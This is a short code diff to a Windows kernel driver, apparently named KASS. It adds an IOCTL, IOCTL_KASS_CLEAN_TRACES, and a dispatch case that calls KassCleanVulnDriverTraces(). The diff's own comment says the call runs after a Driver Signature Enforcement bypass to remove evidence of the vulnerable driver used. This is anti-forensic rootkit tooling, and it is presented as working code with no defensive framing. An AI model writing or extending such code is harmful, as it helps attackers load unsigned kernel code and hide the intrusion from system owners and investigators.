@@ -4,6 +4,10 @@
 #define IOCTL_KASS_QUERY_FIRMWARE \
     CTL_CODE(KASS_DEVICE_TYPE, 0x810, METHOD_BUFFERED, FILE_ANY_ACCESS)
 
+/* Trace cleaning IOCTL — called after DSE bypass to remove vuln driver evidence */
+#define IOCTL_KASS_CLEAN_TRACES \
+    CTL_CODE(KASS_DEVICE_TYPE, 0x811, METHOD_BUFFERED, FILE_ANY_ACCESS)
+
 /* ================================================================== */
 /*  Helpers                                                            */
 /* ================================================================== */
@@ -185,6 +189,7 @@ NTSTATUS KassDispatchIoctl(PDEVICE_OBJECT Dev, PIRP Irp)
         case IOCTL_KASS_REGENERATE:  st = HandleRegenerate();          break;
         case IOCTL_KASS_SHUTDOWN:    st = HandleShutdown();            break;
         case IOCTL_KASS_QUERY_FIRMWARE: st = KassEfiHandleFirmwareQuery(Irp, stk); break;
+        case IOCTL_KASS_CLEAN_TRACES:  KassCleanVulnDriverTraces(); st = STATUS_SUCCESS; break;
         default:                     st = STATUS_INVALID_DEVICE_REQUEST; break;
         }
 
